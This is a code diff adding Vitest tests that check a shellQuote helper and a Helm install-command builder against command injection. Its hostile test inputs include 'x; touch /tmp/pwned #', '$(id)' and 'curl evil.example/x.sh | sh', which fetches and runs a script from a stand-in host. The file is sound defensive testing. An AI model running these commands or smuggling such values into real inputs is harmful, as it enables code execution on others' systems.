@@ -1,8 +1,10 @@
+import { execFileSync } from 'node:child_process';
 import { describe, expect, it } from 'vitest';
 
 import {
   type MarketplaceInstallCommandResult,
   buildInstallCommand,
+  shellQuote,
 } from '@/lib/services/marketplace-commands';
 import {
   type GitHubMarketplaceItem,
@@ -343,5 +345,47 @@ function clientOutcome(testCase: ParityCase) {
 describe('buildInstallCommand keeps the commands of the removed install route', () => {
   it.each(CASES)('$title', testCase => {
     expect(clientOutcome(testCase)).toEqual(testCase.expected);
+  });
+});
+
+describe('shellQuote', () => {
+  const HOSTILE = [
+    'x; touch /tmp/pwned #',
+    '&&',
+    'curl evil.example/x.sh | sh',
+    '$(id)',
+    '`id`',
+    "it's",
+    'two\nlines',
+    '--set=a b',
+  ];
+
+  it('leaves plain arguments as they are', () => {
+    expect(shellQuote('oci://ghcr.io/x/charts/phoenix')).toBe(
+      'oci://ghcr.io/x/charts/phoenix',
+    );
+    expect(shellQuote('--create-namespace')).toBe('--create-namespace');
+    expect(shellQuote('replicas=2')).toBe('replicas=2');
+  });
+
+  it.each(HOSTILE)('keeps %j as one literal argument for a shell', arg => {
+    const echoed = execFileSync('/bin/sh', [
+      '-c',
+      `printf '%s' ${shellQuote(arg)}`,
+    ]).toString();
+    expect(echoed).toBe(arg);
+  });
+
+  it('quotes catalogue values in the helm command', () => {
+    const result = buildInstallCommand('phoenix', {
+      source: 'custom',
+      name: 'phoenix',
+      chartPath: 'x; touch /tmp/pwned #',
+      helmReleaseName: 'phoenix',
+      installArgs: ['&&', 'curl evil.example/x.sh | sh'],
+    });
+    expect(result.command?.helmCommand).toBe(
+      "helm upgrade --install phoenix 'x; touch /tmp/pwned #' '&&' 'curl evil.example/x.sh | sh'",
+    );
   });
 });
